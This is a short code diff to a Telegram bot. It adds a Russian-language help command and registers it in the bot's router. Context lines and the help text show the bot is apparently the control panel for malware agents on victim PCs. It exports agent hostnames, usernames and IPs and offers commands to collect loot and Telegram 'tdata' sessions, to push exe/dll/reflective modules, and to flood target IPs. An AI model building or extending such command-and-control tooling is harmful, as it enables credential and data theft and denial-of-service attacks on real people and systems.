@@ -365,6 +365,16 @@ class Bot:
                                   ("id", "hostname", "username", "os", "version", "ip", "last_seen")))
         await msg.answer_document(BufferedInputFile(("\n".join(lines)).encode(), filename="agents.csv"))
 
+    async def cmd_help(self, msg: Message) -> None:
+        await msg.answer(
+            "<b>Команды</b>\n"
+            "/menu /list /find /status /export /cleanup /loot /flagged\n"
+            "/module <имя> [ver] [exe|dll|reflect] — затем файл\n"
+            "/module_url <url> … · /modules · /mdelete <id>\n"
+            "/tdata [пароль] после tdata.zip · /flood <ip> … · /flood_stop\n"
+            "/cancel\n\n"
+            "Карточка ПК: Файлы / Сбор / Система; заметка с «!» ставит флаг.")
+
     async def cmd_status(self, msg: Message) -> None:
         st = await store.status_counts()
         stale = await store.stale_count(config.AGENT_VERSION)
@@ -1087,6 +1097,7 @@ def build_router(bot: Bot) -> Router:
     r.message(Command("list"))(bot.cmd_list)
     r.message(Command("find"))(bot.cmd_find)
     r.message(Command("status"))(bot.cmd_status)
+    r.message(Command("help"))(bot.cmd_help)
     r.message(Command("export"))(bot.cmd_export)
     r.message(Command("cleanup"))(bot.cmd_cleanup)
     r.message(Command("modules"))(bot.cmd_modules)
